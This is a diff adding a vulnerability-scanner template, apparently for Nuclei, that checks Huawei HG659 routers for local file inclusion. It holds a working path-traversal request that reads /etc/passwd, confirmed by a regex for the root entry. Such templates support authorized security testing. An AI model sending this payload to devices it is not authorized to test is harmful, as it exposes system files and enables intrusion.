@@ -1,0 +1,22 @@
+id: huawei-hg659-lfi
+info:
+  name: HUAWEI HG659 - Local File Inclusion
+  severity: high
+  tags:
+  - lfi
+  - huawei
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/lib///....//....//....//....//....//....//....//....//etc//passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: and
+    regex:
+    - 'root:.*:0:0:'
+  - type: status
+    status:
+    - 200
